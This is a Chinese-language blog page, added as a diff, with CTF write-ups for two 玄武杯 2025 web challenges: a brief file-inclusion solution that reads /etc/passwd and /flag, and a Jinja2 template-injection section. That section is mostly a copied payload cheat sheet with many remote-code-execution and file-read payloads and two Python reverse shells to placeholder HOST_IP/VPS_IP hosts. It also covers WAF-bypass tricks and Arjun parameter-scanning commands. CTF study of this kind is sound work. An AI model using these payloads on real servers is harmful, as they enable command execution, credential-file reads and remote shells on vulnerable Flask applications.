@@ -1,0 +1,381 @@
+<!DOCTYPE html><html lang="en" data-theme="light"><head><meta charset="UTF-8"><meta http-equiv="X-UA-Compatible" content="IE=edge"><meta name="viewport" content="width=device-width, initial-scale=1.0,viewport-fit=cover"><title>玄武杯 | 深坑夜谈的知识星球</title><meta name="author" content="深坑夜谈,wzc2305012129@foxmail.com"><meta name="copyright" content="深坑夜谈"><meta name="format-detection" content="telephone=no"><meta name="theme-color" content="#ffffff"><meta name="description" content="[玄武杯 2025]ez_include文件包含   PHP伪协议  目录穿越 思路 主要是get请求 他对get请求内容进行限制将page的.替换为空格 并且不允许&lt;?和php（限制了php:&#x2F;&#x2F;包装器的使用） 他有include而且还是用的我们的page参数 过程可以先尝试读取一下&#x2F;etc&#x2F;passwd 发现可以读之后直接尝试&#x2F;flag可以读到 [玄武杯 2">
+<meta property="og:type" content="article">
+<meta property="og:title" content="玄武杯">
+<meta property="og:url" content="https://shenkengyetan.github.io/2026/11/06/%E7%8E%84%E6%AD%A6%E6%9D%AF/index.html">
+<meta property="og:site_name" content="深坑夜谈的知识星球">
+<meta property="og:description" content="[玄武杯 2025]ez_include文件包含   PHP伪协议  目录穿越 思路 主要是get请求 他对get请求内容进行限制将page的.替换为空格 并且不允许&lt;?和php（限制了php:&#x2F;&#x2F;包装器的使用） 他有include而且还是用的我们的page参数 过程可以先尝试读取一下&#x2F;etc&#x2F;passwd 发现可以读之后直接尝试&#x2F;flag可以读到 [玄武杯 2">
+<meta property="og:locale" content="en_US">
+<meta property="og:image" content="https://shenkengyetan.github.io/img/zuozhu.jpg">
+<meta property="article:published_time" content="2026-11-06T09:25:37.000Z">
+<meta property="article:modified_time" content="2026-11-08T06:04:26.714Z">
+<meta property="article:author" content="深坑夜谈">
+<meta name="twitter:card" content="summary">
+<meta name="twitter:image" content="https://shenkengyetan.github.io/img/zuozhu.jpg"><script type="application/ld+json">{
+  "@context": "https://schema.org",
+  "@type": "BlogPosting",
+  "headline": "玄武杯",
+  "url": "https://shenkengyetan.github.io/2026/11/06/%E7%8E%84%E6%AD%A6%E6%9D%AF/",
+  "image": "https://shenkengyetan.github.io/img/zuozhu.jpg",
+  "datePublished": "2026-11-06T09:25:37.000Z",
+  "dateModified": "2026-11-08T06:04:26.714Z",
+  "author": [
+    {
+      "@type": "Person",
+      "name": "深坑夜谈",
+      "url": "https://shenkengyetan.github.io"
+    }
+  ]
+}</script><link rel="shortcut icon" href="/img/favicon.png"><link rel="canonical" href="https://shenkengyetan.github.io/2026/11/06/%E7%8E%84%E6%AD%A6%E6%9D%AF/index.html"><link rel="preconnect" href="//cdn.jsdelivr.net"/><link rel="preconnect" href="//busuanzi.ibruce.info"/><link rel="stylesheet" href="/css/index.css?v=5.7.0"><link rel="stylesheet" href="https://cdn.jsdelivr.net/npm/@fortawesome/fontawesome-free@7.3.1/css/all.min.css"><script>
+    (() => {
+      
+    const saveToLocal = {
+      set: (key, value, ttl) => {
+        const data = { value }
+
+        if (ttl != null) {
+          data.expiry = Date.now() + ttl * 86400000
+        }
+
+        localStorage.setItem(key, JSON.stringify(data))
+      },
+      get: key => {
+        const itemStr = localStorage.getItem(key)
+        if (!itemStr) return
+
+        try {
+          const data = JSON.parse(itemStr)
+
+          if (data.expiry && Date.now() > data.expiry) {
+            localStorage.removeItem(key)
+            return
+          }
+
+          return data.value
+        } catch {
+          localStorage.removeItem(key)
+        }
+      }
+    }
+
+    const scriptCache = new Map()
+    const cssCache = new Map()
+    window.btf = {
+      saveToLocal,
+      getScript: (url, attr = {}) => {
+        if (scriptCache.has(url)) {
+          return scriptCache.get(url)
+        }
+
+        const promise = new Promise((resolve, reject) => {
+          const script = document.createElement('script')
+
+          script.src = url
+          script.async = true
+
+          for (const key in attr) {
+            script.setAttribute(key, attr[key])
+          }
+
+          script.onload = resolve
+          script.onerror = reject
+
+          document.head.appendChild(script)
+        })
+
+        scriptCache.set(url, promise)
+
+        return promise
+      },
+      getCSS: (url, id) => {
+        if (cssCache.has(url)) {
+          return cssCache.get(url)
+        }
+
+        const promise = new Promise((resolve, reject) => {
+          const link = document.createElement('link')
+
+          link.rel = 'stylesheet'
+          link.href = url
+
+          if (id) {
+            link.id = id
+          }
+
+          link.onload = resolve
+          link.onerror = reject
+
+          document.head.appendChild(link)
+        })
+
+        cssCache.set(url, promise)
+
+        return promise
+      },
+      addGlobalFn: (key, fn, name = false, parent = window) => {
+        if (!false && key.startsWith('pjax')) return
+        const globalFn = parent.globalFn || {}
+        globalFn[key] = globalFn[key] || {}
+        globalFn[key][name || Object.keys(globalFn[key]).length] = fn
+        parent.globalFn = globalFn
+      }
+    }
+  
+      
+      const metaThemeColor = document.querySelector('meta[name="theme-color"]')
+      const activateDarkMode = () => {
+        document.documentElement.dataset.theme = 'dark'
+        if (metaThemeColor !== null) {
+          metaThemeColor.setAttribute('content', '#0d0d0d')
+        }
+      }
+      const activateLightMode = () => {
+        document.documentElement.dataset.theme = 'light'
+        if (metaThemeColor !== null) {
+          metaThemeColor.setAttribute('content', '#ffffff')
+        }
+      }
+
+      btf.activateDarkMode = activateDarkMode
+      btf.activateLightMode = activateLightMode
+
+      const theme = saveToLocal.get('theme')
+    
+          theme === 'dark' ? activateDarkMode() : theme === 'light' ? activateLightMode() : null
+        
+      
+      const asideStatus = saveToLocal.get('aside-status')
+      if (asideStatus !== undefined) {
+        document.documentElement.classList.toggle('hide-aside', asideStatus === 'hide')
+      }
+    
+      
+    const detectApple = () => {
+      if (/iPad|iPhone|iPod|Macintosh/.test(navigator.userAgent)) {
+        document.documentElement.classList.add('apple')
+      }
+    }
+    detectApple()
+  
+    })()
+  </script><script>const GLOBAL_CONFIG = {
+  root: '/',
+  algolia: undefined,
+  localSearch: undefined,
+  translate: undefined,
+  highlight: {"plugin":"highlight.js","highlightCopy":true,"highlightLang":true,"highlightHeightLimit":false,"highlightFullpage":false,"highlightMacStyle":true},
+  copy: {
+    success: 'Copy Successful',
+    error: 'Copy Failed',
+    noSupport: 'Browser Not Supported'
+  },
+  relativeDate: {
+    homepage: false,
+    post: false
+  },
+  runtime: '',
+  dateSuffix: {
+    just: 'Just now',
+    min: 'minutes ago',
+    hour: 'hours ago',
+    day: 'days ago',
+    month: 'months ago'
+  },
+  copyright: undefined,
+  lightbox: 'null',
+  Snackbar: undefined,
+  infinitegrid: {
+    js: 'https://cdn.jsdelivr.net/npm/@egjs/infinitegrid@4.13.0/dist/infinitegrid.min.js',
+    buttonText: 'Load More'
+  },
+  isPhotoFigcaption: false,
+  islazyloadPlugin: false,
+  isAnchor: false,
+  percent: {
+    toc: true,
+    rightside: false,
+  },
+  autoDarkmode: false
+}</script><script id="config-diff">var GLOBAL_CONFIG_SITE = {
+  title: '玄武杯',
+  isHighlightShrink: false,
+  isToc: true,
+  pageType: 'post'
+}</script><meta name="generator" content="Hexo 8.1.2"></head><body><div class="post" id="body-wrap"><header class="not-top-img" id="page-header"><nav id="nav"><span id="blog-info"><a class="nav-site-title" href="/"><img class="site-icon" src="/img/xiaozhuyou.jpg" alt="Logo"><span class="site-name">深坑夜谈的知识星球</span></a><a class="nav-page-title" href="/"><span class="site-name">玄武杯</span><span class="site-name"><i class="fa-solid fa-circle-arrow-left"></i><span>  Back to Home</span></span></a></span><div id="menus"></div></nav></header><main class="layout" id="content-inner"><div id="post"><div id="post-info"><h1 class="post-title">玄武杯</h1><div id="post-meta"><div class="meta-firstline"><span class="post-meta-date"><i class="far fa-calendar-alt fa-fw post-meta-icon"></i><span class="post-meta-label">Created</span><time class="post-meta-date-created" datetime="2026-11-06T09:25:37.000Z" title="Created 2026-11-06 17:25:37">2026-11-06</time><span class="post-meta-separator">|</span><i class="fas fa-history fa-fw post-meta-icon"></i><span class="post-meta-label">Updated</span><time class="post-meta-date-updated" datetime="2026-11-08T06:04:26.714Z" title="Updated 2026-11-08 14:04:26">2026-11-08</time></span></div><div class="meta-secondline"><span class="post-meta-separator">|</span><span class="post-meta-pv-cv" id="" data-flag-title=""><i class="far fa-eye fa-fw post-meta-icon"></i><span class="post-meta-label">Post Views:</span><span id="busuanzi_value_page_pv"><i class="fa-solid fa-spinner fa-spin"></i></span></span></div></div></div><article class="container post-content" id="article-container"><h1 id="玄武杯-2025-ez-include"><a href="#玄武杯-2025-ez-include" class="headerlink" title="[玄武杯 2025]ez_include"></a>[玄武杯 2025]ez_include</h1><p>文件包含   PHP伪协议  目录穿越</p>
+<h1 id="思路"><a href="#思路" class="headerlink" title="思路"></a>思路</h1><p><img src="https://www.nssctf.cn/files/2026/11/5/c008ee78cf.webp" alt="c008ee78cf.webp"></p>
+<p>主要是get请求</p>
+<p>他对get请求内容进行限制将page的.替换为空格</p>
+<p>并且不允许&lt;?和php（限制了<code>php://</code>包装器的使用）</p>
+<p>他有include而且还是用的我们的page参数</p>
+<h2 id="过程"><a href="#过程" class="headerlink" title="过程"></a>过程</h2><p>可以先尝试读取一下&#x2F;etc&#x2F;passwd</p>
+<p>发现可以读之后直接尝试&#x2F;flag可以读到</p>
+<h1 id="玄武杯-2025-锦家有什么"><a href="#玄武杯-2025-锦家有什么" class="headerlink" title="[玄武杯 2025]锦家有什么"></a>[玄武杯 2025]锦家有什么</h1><p>SSTIJinja2WEB模板注入</p>
+<p><img src="https://raw.githubusercontent.com/shenkengyetan/picgo-bed/master/image-20261106112421279.png" alt="image-20261106112421279"></p>
+<p>发先不能跳转</p>
+<p><img src="https://raw.githubusercontent.com/shenkengyetan/picgo-bed/master/image-20261106112448289.png" alt="image-20261106112448289"></p>
+<p>查看源代码发现文件路径</p>
+<p><img src="https://raw.githubusercontent.com/shenkengyetan/picgo-bed/master/image-20261106112519025.png" alt="image-20261106112519025"></p>
+<p>打开之后让猜参数</p>
+<p>用arjun猜一下</p>
+<p><strong>1. Arjun：最常用的独立命令行工具</strong><br>Arjun 是目前的首选。它自带一个约 <strong>25,000</strong> 词的精选字典，支持 GET、POST（表单&#x2F;JSON）和 Header 参数发现。</p>
+<p>bash</p>
+<pre><code class="language-bash"># 基础GET参数发现
+arjun -u https://target.com/api/endpoint
+
+# 针对JSON API进行POST参数发现
+arjun -u https://target.com/api/endpoint -m JSON
+
+# 使用自定义字典，并设置速率限制以规避WAF
+arjun -u https://target.com/page -w params.txt --rate-limit 30
+它的批量模式（-i targets.txt）适合在信息收集阶段对大量URL进行快速筛查
+
+https://raw.githubusercontent.com/shenkengyetan/picgo-bed/master/image-20261106112826489.png
+
+在这里发现有name参数
+
+输入name={{7*7}}回显49证明有模板注入
+
+more和cat都可以查看文件内容，cat被过滤了
+
+
+
+通用 payload ( Python3 )¶
+jinja2
+# 命令执行_eval
+ {% for x in [].__class__.__base__.__subclasses__() %}
+    {% if x.__init__ is defined and x.__init__.__globals__ is defined and 'eval' in x.__init__.__globals__['__builtins__']['eval'].__name__ %}
+        {{ x.__init__.__globals__['__builtins__']['eval']('__import__("os").popen("ls /").read()') }}
+    {% endif %}
+{% endfor %}
+
+# 命令执行_os.py
+{% for x in [].__class__.__base__.__subclasses__() %}
+    {% if x.__init__ is defined and x.__init__.__globals__ is defined and 'os' in x.__init__.__globals__ %}
+        {{ x.__init__.__globals__['os'].popen('ls /').read() }}
+    {% endif %}
+{% endfor %}
+
+# 命令执行_popen
+{% for x in [].__class__.__base__.__subclasses__() %}
+    {% if x.__init__ is defined and x.__init__.__globals__ is defined and 'popen' in x.__init__.__globals__ %}
+        {{ x.__init__.__globals__['popen']('ls /').read() }}
+    {% endif %}
+{% endfor %}
+
+# 命令执行__frozen_importlib.BuiltinImporter
+{% for x in [].__class__.__base__.__subclasses__() %}
+    {% if 'BuiltinImporter' in x.__name__ %}
+        {{ x["load_module"]("os")["popen"]("ls /").read() }}
+    {% endif %}
+{% endfor %}
+
+# 命令执行_linecache
+{% for x in [].__class__.__base__.__subclasses__() %}
+    {% if x.__init__ is defined and x.__init__.__globals__ is defined and 'linecache' in x.__init__.__globals__ %}
+        {{ x.__init__.__globals__['linecache']['os'].popen('ls /').read() }}
+    {% endif %}
+{% endfor %}
+
+
+# 命令执行_exec(无回显故反弹shell)
+{% for x in [].__class__.__base__.__subclasses__() %}
+    {% if x.__init__ is defined and x.__init__.__globals__ is defined and 'exec' in x.__init__.__globals__['__builtins__']['exec'].__name__ %}
+        {{ x.__init__.__globals__['__builtins__']['exec']('import socket,subprocess,os;s=socket.socket(socket.AF_INET,socket.SOCK_STREAM);s.connect(("HOST_IP",Port));os.dup2(s.fileno(),0); os.dup2(s.fileno(),1);os.dup2(s.fileno(),2);import pty; pty.spawn("sh")')}}
+    {% endif %}
+{% endfor %}
+
+{{().__class__.__bases__[0].__subclasses__()[216].__init__.__globals__['__builtins__']['exec']('import socket,subprocess,os;s=socket.socket(socket.AF_INET,socket.SOCK_STREAM);s.connect(("VPS_IP",端口));os.dup2(s.fileno(),0); os.dup2(s.fileno(),1);os.dup2(s.fileno(),2);import pty; pty.spawn("sh")')}}
+
+# 命令执行_catch_warnings 
+{% for x in [].__class__.__base__.__subclasses__() %}{% if 'war' in x.__name__ %}{{ x.__init__.__globals__['__builtins__'].eval("__import__('os').popen('whoami').read()") }}{% endif %}{% endfor %}
+
+# catch_warnings 读取文件
+{% for x in [].__class__.__base__.__subclasses__() %}{% if x.__name__=='catch_warnings' %}{{ x.__init__.__globals__['__builtins__'].open('/app/flag', 'r').read() }}{% endif %}{% endfor %}
+
+# _frozen_importlib_external.FileLoader 读取文件
+ {% for x in [].__class__.__base__.__subclasses__() %} # {% for x in [].__class__.__bases__[0].__subclasses__() %}
+    {% if 'FileLoader' in x.__name__ %}
+        {{ x["get_data"](0,"/etc/passwd")}}
+    {% endif %}
+{% endfor %}
+
+# 其他RCE
+{{config.__class__.__init__.__globals__['os'].popen('ls').read()}}
+
+{{g.pop.__globals__.__builtins__['__import__']('os').popen('ls').read()}}
+
+{{url_for.__globals__.__builtins__['__import__']('os').popen('ls').read()}}
+
+{{lipsum.__globals__.__builtins__['__import__']('os').popen('ls').read()}}
+
+{{get_flashed_messages.__globals__.__builtins__['__import__']('os').popen('ls').read()}}
+
+{{application.__init__.__globals__.__builtins__['__import__']('os').popen('ls').read()}}
+
+{{self.__init__.__globals__.__builtins__['__import__']('os').popen('ls').read()}}
+
+{{cycler.__init__.__globals__.__builtins__['__import__']('os').popen('ls').read()}}
+
+{{joiner.__init__.__globals__.__builtins__['__import__']('os').popen('ls').read()}}
+
+{{namespace.__init__.__globals__.__builtins__['__import__']('os').popen('ls').read()}}
+
+{{url_for.__globals__.current_app.add_url_rule('/1333337',view_func=url_for.__globals__.__builtins__['__import__']('os').popen('ls').read)}}
+
+
+🔤 编码绕过：利用解析差异
+当WAF基于原始字节或字符进行简单的字符串匹配时，编码可以改变Payload的“外观”。
+
+URL编码：最基础且常用。将整个Payload或其中的敏感字符（如{ } _）进行URL编码，例如{{变成%7B%7B。这能绕过只检查原始URL的浅层规则。
+
+Unicode/十六进制/八进制转义：在Jinja2的字符串上下文中，可以用转义序列来“拼”出被禁的字符。例如，下划线_可以被表示为\x5f（十六进制）、\137（八进制）或\u005f（Unicode）。
+
+示例：{{ cycler.\x5f\x5finit\x5f\x5f }}可以绕过对__init__的过滤。
+
+Base64编码：将敏感字符串（如__import__）进行Base64编码，然后在Payload中通过过滤器解码。例如：{{ 'X19pbXBvcnRfXw=='|b64decode }}。
+
+注意：编码绕过的关键在于编码后的数据在到达模板引擎时能被正确地解码并还原。如果中间件（如Web框架）先进行了一层解码，而WAF检查的是解码后的内容，那么编码绕过就可能失效。
+
+🧩 更强大的绕过思路：从“语法”层面进行规避
+当编码被针对，或者WAF会进行归一化处理时，更有效的方法是从Jinja2的语法层面构造等价的Payload，这比单纯的编码更根本。
+
+1. 字符串拼接（绕过子串黑名单）
+如果WAF直接匹配os、class、flag等子串，可以在运行时将它们拼接起来，这样原始Payload中就不会出现完整的敏感词。
+
+使用 ~ 运算符：{{ lipsum["__globals__"]["o"~"s"]["popen"]("cat /flag")["read"]() }}
+
+使用 + 运算符：{{ ''['__cla' + 'ss__'] }}
+
+使用 join 过滤器：{{ ['__cla','ss__']|join }}
+
+2. 使用 attr() 过滤器（绕过点号 . 或双下划线 __ 的过滤）
+如果WAF拦截了.或__，attr()过滤器可以通过字符串来访问属性，从而完全避开对特定字符的依赖。
+
+标准用法：{{ ''|attr('__class__') }}
+
+结合字符串拼接：{{ ''|attr('__cla'~'ss__') }}，进一步增强隐蔽性。
+
+3. 使用 request.args 传递敏感字符串
+如果WAF对用户输入的name参数检查极严，可以将恶意字符串放在URL的另一个参数中，然后在模板里通过request.args来获取。WAF可能只检查了name参数，而忽略了evil参数。
+
+URL：?name={{ request.args.evil }}&evil=__class__
+
+这样，name参数在WAF看来是干净的，但模板渲染时，request.args.evil会被替换成__class__。
+
+4. 使用 {% set %} 定义变量
+如果{% %}语句块没有被过滤，可以用set来拼接字符串，这在某些CTF题目中是关键的突破口。
+
+示例：{% set o='o'~'s' %}{{ lipsum.__globals__[o].popen('id').read() }}
+
+5. 改用方括号 [] 进行属性访问
+如果点号.被拦截，可以使用字典风格的方括号来访问属性，这在Jinja2中是完全合法的。
+
+示例：{{ lipsum["__globals__"]["os"]["popen"]("id")["read"]() }}
+
+🛠️ 工具辅助：自动化绕过
+在CTF或自动化测试中，可以使用专门工具来应对复杂的WAF绕过。
+
+焚靖 (fenjing)：一个针对Jinja2 SSTI的自动化绕过脚本，集成了大部分CTF中常见的WAF绕过技巧，能自动进行编码和Payload变换。
+
+SSTImap：也内置了丰富的Payload变形和编码选项，可以应对一定程度的WAF过滤。
+</code></pre>
+</article><div class="post-copyright"><div class="post-copyright__author"><span class="post-copyright-meta"><i class="fas fa-circle-user fa-fw"></i>Author: </span><span class="post-copyright-info"><a href="https://shenkengyetan.github.io">深坑夜谈</a></span></div><div class="post-copyright__type"><span class="post-copyright-meta"><i class="fas fa-square-arrow-up-right fa-fw"></i>Link: </span><span class="post-copyright-info"><a href="https://shenkengyetan.github.io/2026/11/06/%E7%8E%84%E6%AD%A6%E6%9D%AF/">https://shenkengyetan.github.io/2026/11/06/%E7%8E%84%E6%AD%A6%E6%9D%AF/</a></span></div><div class="post-copyright__notice"><span class="post-copyright-meta"><i class="fas fa-circle-exclamation fa-fw"></i>Copyright Notice: </span><span class="post-copyright-info">All articles on this blog are licensed under <a target="_blank" rel="noopener" href="https://creativecommons.org/licenses/by-nc-sa/4.0/">CC BY-NC-SA 4.0</a> unless otherwise stated.</span></div></div><div class="tag_share"><div class="post-share"><div class="social-share" data-image="/img/zuozhu.jpg" data-sites="facebook,x,wechat,weibo,qq"></div><link rel="stylesheet" href="https://cdn.jsdelivr.net/npm/butterfly-extsrc@1.1.6/sharejs/dist/css/share.min.css" media="print" onload="this.media='all'"><script src="https://cdn.jsdelivr.net/npm/butterfly-extsrc@1.1.6/sharejs/dist/js/social-share.min.js" defer></script></div></div><nav class="pagination-post" id="pagination"><a class="pagination-related" href="/2026/11/08/HCTF-2018-WarmUp/" title="[HCTF 2018]WarmUp"><div class="cover" style="background: var(--default-bg-color)"></div><div class="info"><div class="info-1"><div class="info-item-1">Previous</div><div class="info-item-2">[HCTF 2018]WarmUp</div></div><div class="info-2"><div class="info-item-1">我们打开网站会发现给出一个笑脸  我们检查源码发现有soure.php这个文件 打开之后  显示出php代码 逐段看： php 12345$_page = mb_substr(    $page,    0,    mb_strpos($page . &#x27;?&#x27;, &#x27;?&#x27;));    假设： php 1$page = &quot;source.php?/../../../../ffffllllaaaagggg&quot;;    先执行： php 1$page . &#x27;?&#x27;    得到： text 1source.php?/../../../../ffffllllaaaagggg?    然后： php 1mb_strpos(&quot;source.php?/../../../../ffffllllaaaagggg?&quot;, &#x27;?&#x27;)    mb_strpos 找第一个 ? 的位置，返回的是索引，从 0 开始。 source.php 长度是 10： text 12s o u r c e . p h ...</div></div></div></a><a class="pagination-related" href="/2026/11/03/git%E4%BD%BF%E7%94%A8/" title="git使用"><div class="cover" style="background: var(--default-bg-color)"></div><div class="info text-right"><div class="info-1"><div class="info-item-1">Next</div><div class="info-item-2">git使用</div></div><div class="info-2"><div class="info-item-1">初始配置与建库1234git config --global user.name &quot;你的名字&quot;      # 设置全局用户名git config --global user.email &quot;you@mail.com&quot; # 设置全局邮箱git init                                      # 在当前目录初始化仓库git clone &lt;url&gt;                               # 克隆远程仓库到本地  日常工作流（最常用）12345git status                    # 查看当前状态（改动、暂存区）git add &lt;文件&gt;                # 添加单个文件到暂存区git add .                     # 添加所有改动git commit -m &quot;提交说明&quot;      # 提交暂存区内容git log --oneline             # 查看简洁版提交历史  分支操作1...</div></div></div></a></nav></div><div class="aside-content" id="aside-content"><div class="card-widget card-info text-center"><div class="avatar-img"><img src="/img/zuozhu.jpg" onerror="this.onerror=null;this.src='/img/friend_404.gif'" alt="avatar"/></div><div class="author-info-name">深坑夜谈</div><div class="author-info-description">目前用来上传自己的垃圾资料</div><div class="site-data"><a href="/archives/"><div class="headline">Articles</div><div class="length-num">9</div></a><a href="/tags/"><div class="headline">Tags</div><div class="length-num">0</div></a><a href="/categories/"><div class="headline">Categories</div><div class="length-num">0</div></a></div><a id="card-info-btn" target="_blank" rel="noopener" href="https://github.com/xxxxxx"><i class="fab fa-github"></i><span>Follow Me</span></a></div><div class="card-widget card-announcement"><div class="item-headline"><i class="fas fa-bullhorn fa-shake"></i><span>Announcement</span></div><div class="announcement_content">This is my Blog</div></div><div class="sticky_layout"><div class="card-widget" id="card-toc"><div class="item-headline"><i class="fas fa-stream"></i><span>Contents</span><span class="toc-percentage"></span></div><div class="toc-content"><ol class="toc"><li class="toc-item toc-level-1"><a class="toc-link" href="#%E7%8E%84%E6%AD%A6%E6%9D%AF-2025-ez-include"><span class="toc-number">1.</span> <span class="toc-text">[玄武杯 2025]ez_include</span></a></li><li class="toc-item toc-level-1"><a class="toc-link" href="#%E6%80%9D%E8%B7%AF"><span class="toc-number">2.</span> <span class="toc-text">思路</span></a><ol class="toc-child"><li class="toc-item toc-level-2"><a class="toc-link" href="#%E8%BF%87%E7%A8%8B"><span class="toc-number">2.1.</span> <span class="toc-text">过程</span></a></li></ol></li><li class="toc-item toc-level-1"><a class="toc-link" href="#%E7%8E%84%E6%AD%A6%E6%9D%AF-2025-%E9%94%A6%E5%AE%B6%E6%9C%89%E4%BB%80%E4%B9%88"><span class="toc-number">3.</span> <span class="toc-text">[玄武杯 2025]锦家有什么</span></a></li></ol></div></div><div class="card-widget card-recent-post"><div class="item-headline"><i class="fas fa-history"></i><span>Recent Posts</span></div><div class="aside-list"><div class="aside-list-item no-cover"><div class="content"><a class="title" href="/2026/11/08/HCTF-2018-WarmUp/" title="[HCTF 2018]WarmUp">[HCTF 2018]WarmUp</a><time datetime="2026-11-08T05:49:34.000Z" title="Created 2026-11-08 13:49:34">2026-11-08</time></div></div><div class="aside-list-item no-cover"><div class="content"><a class="title" href="/2026/11/06/%E7%8E%84%E6%AD%A6%E6%9D%AF/" title="玄武杯">玄武杯</a><time datetime="2026-11-06T09:25:37.000Z" title="Created 2026-11-06 17:25:37">2026-11-06</time></div></div><div class="aside-list-item no-cover"><div class="content"><a class="title" href="/2026/11/03/git%E4%BD%BF%E7%94%A8/" title="git使用">git使用</a><time datetime="2026-11-03T02:26:32.000Z" title="Created 2026-11-03 10:26:32">2026-11-03</time></div></div><div class="aside-list-item no-cover"><div class="content"><a class="title" href="/2026/11/03/SQL%E5%9F%BA%E7%A1%80/" title="MySQL数据库约束">MySQL数据库约束</a><time datetime="2026-11-03T02:00:00.000Z" title="Created 2026-11-03 10:00:00">2026-11-03</time></div></div><div class="aside-list-item no-cover"><div class="content"><a class="title" href="/2026/11/03/%E7%BA%A6%E6%9D%9F/" title="Untitled">Untitled</a><time datetime="2026-11-03T01:48:18.339Z" title="Created 2026-11-03 09:48:18">2026-11-03</time></div></div></div></div></div></div></main><footer id="footer"><div class="footer-other"><div class="footer-copyright"><span class="copyright">&copy;&nbsp;2025 - 2026 By 深坑夜谈</span><span class="framework-info"><span>Framework </span><a target="_blank" rel="noopener" href="https://hexo.io">Hexo 8.1.2</a><span class="footer-separator">|</span><span>Theme </span><a target="_blank" rel="noopener" href="https://github.com/jerryc127/hexo-theme-butterfly">Butterfly 5.7.0</a></span></div></div></footer></div><div id="rightside"><div id="rightside-config-hide"><button id="readmode" type="button" title="Reading Mode"><i class="fas fa-book-open"></i></button><button id="darkmode" type="button" title="Toggle Between Light and Dark Mode"><i class="fas fa-adjust"></i></button><button id="hide-aside-btn" type="button" title="Toggle Between Single-column and Double-column"><i class="fas fa-arrows-alt-h"></i></button></div><div id="rightside-config-show"><button id="rightside-config" type="button" title="Settings"><i class="fas fa-cog fa-spin"></i></button><button class="close" id="mobile-toc-button" type="button" title="Table of Contents"><i class="fas fa-list-ul"></i></button><button id="go-up" type="button" title="Back to Top"><span class="scroll-percent"></span><i class="fas fa-arrow-up"></i></button></div></div><div><script src="/js/utils.js?v=5.7.0"></script><script src="/js/main.js?v=5.7.0"></script><div class="js-pjax"></div><script async data-pjax src="//busuanzi.ibruce.info/busuanzi/2.3/busuanzi.pure.mini.js"></script></div></body></html>
